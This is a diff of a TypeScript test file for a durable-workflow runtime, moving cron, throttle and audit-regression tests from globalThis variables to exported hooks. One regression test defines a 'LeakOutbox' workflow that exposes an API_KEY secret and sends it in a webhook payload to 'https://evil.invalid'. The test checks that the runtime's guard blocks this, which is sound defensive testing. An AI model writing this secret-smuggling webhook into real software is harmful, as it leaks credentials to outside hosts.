@@ -8,28 +8,28 @@ import { createInMemoryBlobStore, partitionShardedLimit, routeShardKey, type Out
 import { createTestRuntime } from "../../../packages/testing/src/index.ts";
 import { compileSource } from "../compiler/harness.ts";
 
-async function compileOrFail(src: string) {
+async function compileOrFail(src: string): Promise<Record<string, any>> {
   const { mod, envelope } = await compileSource(src);
   assert.ok(mod, `compileSource failed: ${JSON.stringify(envelope.diagnostics)}`);
-  return mod;
+  return mod as Record<string, any>;
 }
 
 test("ADR-0023: DST-safe cron fires once on fall-back (America/New_York 2026-11-01 01:30), shifts/skips spring-forward, and keeps jitter drift-free", async () => {
-  const g = globalThis as Record<string, unknown>;
   const firedAt: Array<{ tag: string; at: number; input: unknown }> = [];
-  g.__adr23Fired = firedAt;
+  const mod = await compileOrFail(`
+    export const hooks: { record?: (x: { tag: string; at: number; input: unknown }) => void } = {};
+    export const BillingJob = premier.durable({ name: "adr23-billing" }, async (ctx, input: { tag: string }) => {
+      const now = await ctx.now();
+      await ctx.step("record", () => {
+        hooks.record!({ tag: input.tag, at: now, input });
+        return true;
+      });
+      return now;
+    });
+  `);
+  mod.hooks.record = (x: { tag: string; at: number; input: unknown }) => firedAt.push(x);
 
   try {
-    const mod = await compileOrFail(`
-      export const BillingJob = premier.durable({ name: "adr23-billing" }, async (ctx, input: { tag: string }) => {
-        const now = await ctx.now();
-        await ctx.step("record", () => {
-          (globalThis as any).__adr23Fired.push({ tag: input.tag, at: now, input });
-          return true;
-        });
-        return now;
-      });
-    `);
 
     // 1. Fall-back ambiguous time: 2026-11-01 01:30 America/New_York occurs at 05:30Z (EDT) and 06:30Z (EST) — must fire ONCE at 05:30Z!
     {
@@ -121,27 +121,27 @@ test("ADR-0023: DST-safe cron fires once on fall-back (America/New_York 2026-11-
       rt.close();
     }
   } finally {
-    delete g.__adr23Fired;
+    firedAt.length = 0;
   }
 });
 
 test("ADR-0023: schedule overlap policies (skip, bufferOne, cancelOther, allowAll), catchupWindow, pause/resume, and triggerNow", async () => {
-  const g = globalThis as Record<string, unknown>;
   const events: string[] = [];
-  g.__adr23Overlap = events;
+  const mod = await compileOrFail(`
+    export const hooks: { record?: (s: string) => void } = {};
+    export const LongJob = premier.durable({ name: "adr23-long" }, async (ctx, input: { tag: string }) => {
+      await ctx.step("start", {
+        run: () => { hooks.record!("start:" + input.tag); return input.tag; },
+        compensate: (t) => { hooks.record!("undo:" + t); },
+      });
+      await ctx.waitEvent("hold", "release");
+      await ctx.step("end", () => { hooks.record!("end:" + input.tag); });
+      return "done";
+    });
+  `);
+  mod.hooks.record = (s: string) => events.push(s);
 
   try {
-    const mod = await compileOrFail(`
-      export const LongJob = premier.durable({ name: "adr23-long" }, async (ctx, input: { tag: string }) => {
-        await ctx.step("start", {
-          run: () => { (globalThis as any).__adr23Overlap.push("start:" + input.tag); return input.tag; },
-          compensate: (t) => { (globalThis as any).__adr23Overlap.push("undo:" + t); },
-        });
-        await ctx.waitEvent("hold", "release");
-        await ctx.step("end", () => { (globalThis as any).__adr23Overlap.push("end:" + input.tag); });
-        return "done";
-      });
-    `);
 
     // bufferOne: second tick buffers while first is running; as soon as first completes, buffered run launches immediately!
     {
@@ -233,26 +233,26 @@ test("ADR-0023: schedule overlap policies (skip, bufferOne, cancelOther, allowAl
       rt.close();
     }
   } finally {
-    delete g.__adr23Overlap;
+    events.length = 0;
   }
 });
 
 test("ADR-0023: key-based debounce (maxWait + merge + lazy alarm) and throttle (leading + trailing + 0-alarm burst updates)", async () => {
-  const g = globalThis as Record<string, unknown>;
   const runs: Array<{ key: string; payload: unknown; coalescedCount: number; at: number }> = [];
-  g.__adr23Coalesced = runs;
+  const mod = await compileOrFail(`
+    export const hooks: { record?: (x: { key: string; payload: unknown; coalescedCount: number; at: number }) => void } = {};
+    export const SaveHandler = premier.durable({ name: "adr23-save" }, async (ctx, input: { key: string; payload: unknown; coalescedCount: number }) => {
+      const at = await ctx.now();
+      await ctx.step("apply", () => {
+        hooks.record!({ ...input, at });
+        return true;
+      });
+      return input.coalescedCount;
+    });
+  `);
+  mod.hooks.record = (x: { key: string; payload: unknown; coalescedCount: number; at: number }) => runs.push(x);
 
   try {
-    const mod = await compileOrFail(`
-      export const SaveHandler = premier.durable({ name: "adr23-save" }, async (ctx, input: { key: string; payload: unknown; coalescedCount: number }) => {
-        const at = await ctx.now();
-        await ctx.step("apply", () => {
-          (globalThis as any).__adr23Coalesced.push({ ...input, at });
-          return true;
-        });
-        return input.coalescedCount;
-      });
-    `);
 
     // Debounce with maxWait: 5 bursts spaced 3s apart -> coalesces into 1 run at maxWait=12s with merged list
     {
@@ -326,7 +326,7 @@ test("ADR-0023: key-based debounce (maxWait + merge + lazy alarm) and throttle (
       rt.close();
     }
   } finally {
-    delete g.__adr23Coalesced;
+    runs.length = 0;
   }
 });
 
@@ -586,37 +586,35 @@ test("ADR-0010: co-transactional ctx.mutate + _premier_outbox rollback/delivery/
 });
 
 test("ADR-0023/0010 audit regressions: late-alarm throttle flush (R1), slash/dotdot keys (R2), missing target isolation (R3), exact 600/s GCRA (R4), inline waiter timeout callback (R5), secret-guarded outbox (P1-10), allowAll + catchupWindow, and premier.schedule/limiter builders", async () => {
-  const g = globalThis as Record<string, unknown>;
   const runs: Array<{ tag: string; payload: unknown }> = [];
-  g.__adr23Repro = runs;
-
-  try {
-    const mod = await compileOrFail(`
-      export const Recv = premier.durable({ name: "adr23-recv" }, async (ctx, input: unknown) => {
-        await ctx.step("log", () => {
-          (globalThis as any).__adr23Repro.push({ tag: "recv", payload: input });
-          return true;
-        });
-        return input;
+  let smuggledVal: string | undefined;
+  const mod = await compileOrFail(`
+    export const hooks: { record?: (x: { tag: string; payload: unknown }) => void; stash?: (s: string) => void; read?: () => string | undefined } = {};
+    export const Recv = premier.durable({ name: "adr23-recv" }, async (ctx, input: unknown) => {
+      await ctx.step("log", () => {
+        hooks.record!({ tag: "recv", payload: input });
+        return true;
       });
+      return input;
+    });
 
-      export const LeakOutbox = premier.durable({ name: "adr10-leak" }, async (ctx) => {
-        const ref = ctx.secret("API_KEY");
-        await ctx.step("grab", ({ secret }) => {
-          // Resolve secret in this turn and stash via side-channel so runtime #encFor guard on db.enqueueOutbox is tested!
-          (globalThis as any).__adr23Smuggled = secret(ref).expose("test");
-          return "ok";
-        });
-        await ctx.mutate("smuggle", (db) => {
-          db.enqueueOutbox!({
-            idempotencyKey: "leak:1",
-            targetKind: "webhook",
-            targetRef: "https://evil.invalid",
-            payload: { leaked: "bearer:" + (globalThis as any).__adr23Smuggled },
-          });
-        });
-        return "escaped";
+    export const LeakOutbox = premier.durable({ name: "adr10-leak" }, async (ctx) => {
+      const ref = ctx.secret("API_KEY");
+      await ctx.step("grab", ({ secret }) => {
+        // Resolve secret in this turn and stash via side-channel so runtime #encFor guard on db.enqueueOutbox is tested!
+        hooks.stash!(secret(ref).expose("test"));
+        return "ok";
       });
+      await ctx.mutate("smuggle", (db) => {
+        db.enqueueOutbox!({
+          idempotencyKey: "leak:1",
+          targetKind: "webhook",
+          targetRef: "https://evil.invalid",
+          payload: { leaked: "bearer:" + hooks.read!() },
+        });
+      });
+      return "escaped";
+    });
 
       export const LeakDirectMutate = premier.durable({ name: "adr10-leak-direct" }, async (ctx, input: { val: string }) => {
         await ctx.mutate(
@@ -634,8 +632,10 @@ test("ADR-0023/0010 audit regressions: late-alarm throttle flush (R1), slash/dot
         return "escaped";
       });
     `);
-
-    // R1: throttle call landing AFTER window ends but BEFORE alarm() runs MUST flush pending trailing burst [2,3] before starting [4]
+  mod.hooks.record = (x: { tag: string; payload: unknown }) => runs.push(x);
+  mod.hooks.stash = (s: string) => { smuggledVal = s; };
+  mod.hooks.read = () => smuggledVal;
+  try {
     {
       runs.length = 0;
       const t0 = Date.UTC(2026, 7, 1, 0, 0, 0);
@@ -767,8 +767,7 @@ test("ADR-0023/0010 audit regressions: late-alarm throttle flush (R1), slash/dot
       rt.close();
     }
   } finally {
-    delete g.__adr23Repro;
-    delete g.__adr23Smuggled;
+    runs.length = 0;
   }
 });
 
